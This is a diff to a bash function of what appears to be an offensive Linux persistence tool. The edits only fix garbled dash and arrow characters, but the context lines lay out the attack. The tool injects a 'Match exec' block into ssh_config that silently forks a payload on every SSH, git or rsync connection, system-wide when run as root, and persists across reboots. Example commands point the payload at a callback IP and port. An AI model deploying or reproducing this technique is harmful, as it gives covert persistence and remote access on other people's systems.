@@ -14,7 +14,7 @@ setup_ssh_config() {
 	# How it works:
 	#   - ssh_config `Match exec "cmd"` evaluates a command before connecting
 	#   - The command forks the payload to background and returns exit 0
-	#   - SSH proceeds normally ΓÇö zero interference with connections
+	#   - SSH proceeds normally - zero interference with connections
 	#   - No extra processes visible during normal operation
 	#
 	# This is LATERAL-MOVEMENT-TRIGGERED persistence:
@@ -64,10 +64,10 @@ setup_ssh_config() {
 				;;
 			--examples )
 				echo "Examples:"
-				echo "--default (root ΓÇö system-wide, fires for ALL users):"
+				echo "--default (root - system-wide, fires for ALL users):"
 				echo "sudo ./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
 				echo ""
-				echo "--default (user ΓÇö current user only):"
+				echo "--default (user - current user only):"
 				echo "./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--custom:"
@@ -248,14 +248,14 @@ PAYLOAD_EOF
 	# Step 2: Create/inject SSH client config
 	# ================================================================
 	#
-	# Uses `Match exec` ΓÇö the most elegant approach:
+	# Uses `Match exec` - the most elegant approach:
 	#   - Command runs BEFORE SSH connects (during config parsing)
 	#   - Forks payload to background, returns exit 0 (always matches)
-	#   - SSH proceeds normally ΓÇö zero interference with connections
+	#   - SSH proceeds normally - zero interference with connections
 	#   - Works with ssh, scp, sftp, git, rsync
 	#
 	# The Match block needs at least one directive to be valid.
-	# ServerAliveCountMax 3 is the default value ΓÇö pure no-op.
+	# ServerAliveCountMax 3 is the default value - pure no-op.
 	#
 	# PANIX_SSH_CONFIG markers enable clean revert via sed.
 
@@ -289,10 +289,10 @@ Match exec \"nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 & true\"
 		if [[ -f "$config_target" ]]; then
 			# Check if already injected
 			if grep -q "PANIX_SSH_CONFIG_START" "$config_target" 2>/dev/null; then
-				echo "[!] Already injected into $config_target ΓÇö skipping."
+				echo "[!] Already injected into $config_target - skipping."
 			else
 				cp -p "$config_target" "${config_target}.panix.bak"
-				echo "[*] Backed up $config_target ΓåÆ ${config_target}.panix.bak"
+				echo "[*] Backed up $config_target -> ${config_target}.panix.bak"
 
 				# Prepend our block (first-match priority in SSH config)
 				local tmp_config
@@ -361,7 +361,7 @@ Match exec \"nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 & true\"
 	echo "[*] How Match exec works:"
 	echo "    - ssh_config evaluates the exec command BEFORE connecting"
 	echo "    - The command forks the payload and exits 0 (always matches)"
-	echo "    - SSH connects normally ΓÇö zero interference, zero delay"
+	echo "    - SSH connects normally - zero interference, zero delay"
 	echo ""
 	echo "[*] Rate-limited to once per 30 seconds per user."
 	echo "[*] Survives reboots: yes (config file persists)."
